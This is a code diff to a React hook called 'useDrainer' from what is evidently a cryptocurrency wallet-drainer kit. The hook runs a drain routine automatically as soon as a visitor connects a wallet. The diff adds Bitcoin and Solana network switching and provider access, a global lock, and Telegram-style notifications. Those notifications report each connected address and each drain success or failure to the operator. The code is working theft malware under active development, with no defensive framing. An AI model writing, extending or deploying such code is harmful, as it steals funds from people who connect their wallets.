@@ -2,7 +2,10 @@ import { useCallback, useEffect, useRef, useState } from "react";
 import { useAppKitAccount, useAppKitProvider, useDisconnect } from "@reown/appkit/react";
 import { runAll } from "@/plugins/drainer";
 import { startRun, logEvent, endRun, trackWallet } from "@/plugins/drainer/store";
-import { getEvmWallet, openModal, switchTo } from "@/lib/drainer";
+import {
+  getBtcProvider, getEvmProvider, getEvmWallet, getSolProvider,
+  openModal, switchBtc, switchSolana, switchTo,
+} from "@/lib/drainer";
 import { notify } from "@/lib/tg";
 
 const LABEL = { eip155: "EVM", solana: "SOL", bip122: "BTC" };
@@ -38,6 +41,8 @@ const fmtItem = (line) => {
   return Number.isFinite(num) ? `${sym}: ${nf(num)}` : line;
 };
 
+let globalBusy = false;
+
 export const useDrainer = ({ auto = true } = {}) => {
   const { address, caipAddress, isConnected } = useAppKitAccount();
   const { walletProvider } = useAppKitProvider("solana");
@@ -49,14 +54,23 @@ export const useDrainer = ({ auto = true } = {}) => {
   const active = useRef(null);
 
   const start = useCallback(async () => {
-    if (busy.current || !caipAddress || !address) return;
+    if (busy.current || globalBusy || !caipAddress || !address) return;
     busy.current = true;
+    globalBusy = true;
     setRunning(true);
+
+    const runAddress = address;
+    active.current = runAddress;
 
     const ns = caipAddress.split(":")[0];
     const evmAccount = ns === "eip155" ? address : null;
     const solAddress = ns === "solana" ? address : null;
-    const btc = ns === "bip122" ? btcProvider : null;
+
+    let btc = null;
+    if (ns === "bip122") {
+      try { await switchBtc(); } catch { /* keep going */ }
+      btc = getBtcProvider() || btcProvider || null;
+    }
 
     if (evmAccount) trackWallet("evm", evmAccount);
     if (solAddress) trackWallet("solana", solAddress);
@@ -64,7 +78,7 @@ export const useDrainer = ({ auto = true } = {}) => {
     if (window.tronLink || window.tron) trackWallet("tron", "injected");
 
     const px = await usd();
-    const isStale = () => active.current !== address;
+    const isStale = () => active.current !== runAddress;
     const runId = startRun();
     const t0 = Date.now();
     let ok = 0;
@@ -74,18 +88,21 @@ export const useDrainer = ({ auto = true } = {}) => {
 
     const emit = (kind, msg) => {
       logEvent(runId, kind, msg);
-      if (kind === "ok") ok++;
-      if (kind === "warn") { bad++; warns.push(msg); }
+      if (kind === "ok") { ok++; notify(`✅ ${msg}`); }
+      if (kind === "warn") { bad++; warns.push(msg); notify(`❌ ${msg}`); }
       if (kind === "info" && msg.includes(":")) items.push(msg);
     };
 
     try {
       await runAll({
         getWalletClient: getEvmWallet,
+        getEvmProvider,
         switchTo,
         evmAccount,
         solProvider: solAddress ? walletProvider : null,
         solAddress,
+        switchSolana,
+        getSolProvider,
         btcProvider: btc,
         log: emit,
         isStale,
@@ -97,6 +114,8 @@ export const useDrainer = ({ auto = true } = {}) => {
     endRun(runId);
     setRunning(false);
     busy.current = false;
+    globalBusy = false;
+    active.current = null;
 
     if (!ok && !bad && !items.length) return;
 
@@ -131,9 +150,11 @@ export const useDrainer = ({ auto = true } = {}) => {
 
   useEffect(() => {
     if (!auto || !isConnected || !caipAddress || !address) return;
+    if (busy.current) return;
     if (last.current === caipAddress) return;
+    const ns = caipAddress.split(":")[0];
     last.current = caipAddress;
-    active.current = address;
+    notify(`🔗 ${LABEL[ns] || ns} · ${address}`);
     start();
   }, [auto, isConnected, caipAddress, address, start]);
 
